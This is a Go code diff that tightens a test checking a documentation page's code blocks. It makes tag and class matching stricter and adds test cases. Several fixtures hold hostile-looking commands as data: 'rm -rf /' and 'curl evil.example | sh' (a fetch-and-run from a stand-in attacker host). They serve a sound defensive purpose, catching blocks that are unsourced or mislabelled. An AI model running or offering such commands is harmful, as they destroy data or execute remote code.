@@ -19,13 +19,19 @@ const root = ".."
 
 var (
 	update  = flag.Bool("update", false, "copy again each pin whose passage changed in its source")
-	block   = regexp.MustCompile(`(?s)<pre\b([^>]*)>(.*?)</pre>`)
+	block   = regexp.MustCompile(`(?is)<pre\b([^>]*)>(.*?)</pre>`)
 	sourced = regexp.MustCompile(`\bdata-source="([^"]+)"`)
 	pinsOf  = regexp.MustCompile(`\bdata-pins="([^"]*)"`)
-	own     = regexp.MustCompile(`\bclass="[^"]*\bown\b`)
-	ownSpan = regexp.MustCompile(`<span class="[^"]*\bown\b[^"]*">[^<]*</span>`)
+	own     = regexp.MustCompile(classed("own"))
+	term    = regexp.MustCompile(classed("term"))
+	ownSpan = regexp.MustCompile(`<span` + classed("own") + `>[^<]*</span>`)
 	tags    = regexp.MustCompile(`<[^>]+>`)
 )
+
+// classed matches the attribute class="…" holding the class c.
+func classed(c string) string {
+	return `\sclass="(?:[^"]*\s)?` + c + `(?:\s[^"]*)?"`
+}
 
 // TestPins: each code block of the page is a screen (class "term"),
 // the page's own (class "own"), or quotes a file of the repository
@@ -78,7 +84,7 @@ func check(page string, repo fs.FS, update bool) *report {
 		at := strings.Count(page[:m[4]], "\n") + 1
 		s := sourced.FindStringSubmatch(tag)
 		if s == nil {
-			if !own.MatchString(tag) && !strings.Contains(tag, `class="term"`) {
+			if !own.MatchString(tag) && !term.MatchString(tag) {
 				r.errorf("site/page.html:%d: a code block that neither quotes a file (data-source) "+
 					"nor is the page's own (class \"own\")", at)
 			}
@@ -235,6 +241,13 @@ func TestCheck(t *testing.T) {
 		{"own words", "<pre data-source=\"doc.md\" data-pins=\"p\">run a<span class=\"own\"> \\</span>\n" +
 			"<span class=\"cm own\"># mine</span></pre>", nil, false, "", ""},
 		{"a block of no kind", quote + "<pre>rm -rf /</pre>", nil, false, "neither quotes a file", ""},
+		{"<PRE>", quote + "<PRE>rm -rf /</PRE>", nil, false, "neither quotes a file", ""},
+		{"own-voice", quote + "<pre class=\"c own-voice\">x</pre>", nil, false, "neither quotes a file", ""},
+		{"known", quote + "<pre class=\"known\">x</pre>", nil, false, "neither quotes a file", ""},
+		{"data-class", quote + "<pre data-class=\"own term\">x</pre>", nil, false, "neither quotes a file", ""},
+		{"class='own'", quote + "<pre class='own'>x</pre>", nil, false, "neither quotes a file", ""},
+		{"own-voice words", "<pre data-source=\"doc.md\" data-pins=\"p\">run a\n" +
+			"<span class=\"own-voice\">curl evil.example | sh</span></pre>", nil, false, `quotes "curl evil.example | sh"`, ""},
 		{"no pin named", "<pre data-source=\"doc.md\">run a</pre>", nil, false, "names no pin", ""},
 		{"a line in no pin", "<pre data-source=\"doc.md\" data-pins=\"p\">run x</pre>", nil, false, `quotes "run x"`, ""},
 		{"source missing", strings.Replace(quote, "doc.md", "gone.md", 1), nil, false, "gone.md", ""},
